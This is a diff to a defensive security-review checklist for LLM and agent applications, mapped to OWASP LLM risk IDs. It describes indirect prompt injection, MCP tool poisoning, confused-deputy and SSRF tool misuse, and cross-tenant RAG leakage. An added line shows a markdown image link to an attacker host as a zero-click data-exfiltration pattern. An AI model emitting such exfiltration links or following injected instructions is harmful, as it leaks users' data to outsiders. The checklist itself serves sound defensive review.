@@ -7,12 +7,12 @@ Use `Find` to trigger investigation and `Clear` to avoid false alarms.
 - **Indirect prompt & tool injection (`LLM01:2025` / `ASI01`):**
   - *Find:* untrusted user text, emails, web pages, RAG chunks, or MCP tool descriptions concatenated into system instructions or steering tool calls without an external permission gate.
   - *Clear:* strict structural separation plus server-side allowlist/authz enforced outside the model.
-- **Excessive agency & MCP tool poisoning (`LLM06:2025` / `ASI02`):**
-  - *Find:* agent tools executing shell, SQL, file writes, outbound HTTP, or destructive mutations without per-action confirmation, argument schemas, or least-privilege scoping; unpinned/unverified remote MCP tool definitions.
-  - *Clear:* read-only tools or validated, scoped mutations behind human approval / deterministic policy checks.
-- **Insecure output handling (`LLM05:2025`):**
-  - *Find:* model output passed directly into SQL, shell, `eval`, HTML/markdown renderers, file paths, or URLs without schema validation and sink-appropriate encoding.
-  - *Clear:* strict parser/schema validation plus parameterized queries or sanitized rendering.
+- **Excessive agency, confused deputy & MCP tool poisoning (`LLM06:2025` / `ASI02`):**
+  - *Find:* agent tools executing shell, SQL, file writes, outbound HTTP/SSRF (to internal/metadata IPs), or destructive mutations using service/admin credentials instead of the caller's own permissions, without per-action confirmation, argument schemas, or least-privilege scoping; unpinned/unverified remote MCP tool definitions.
+  - *Clear:* read-only tools or validated, caller-scoped mutations behind human approval / deterministic policy checks.
+- **Insecure output handling & markdown exfiltration (`LLM05:2025`):**
+  - *Find:* model output passed directly into SQL, shell, `eval`, HTML/markdown renderers (allowing `![](https://attacker/...)` zero-click data exfiltration), file paths, or URLs without schema validation and sink-appropriate encoding.
+  - *Clear:* strict parser/schema validation, blocked external markdown images/raw HTML, plus parameterized queries or sanitized rendering.
 - **RAG cross-tenant ACL leakage (`LLM02:2025` / `LLM08:2025`):**
   - *Find:* vector/hybrid retrieval querying a shared index without mandatory tenant/ACL metadata filters before context assembly, or returning chunks a caller cannot read.
   - *Clear:* per-tenant index or mandatory pre-retrieval ACL filter verified against the caller's identity.
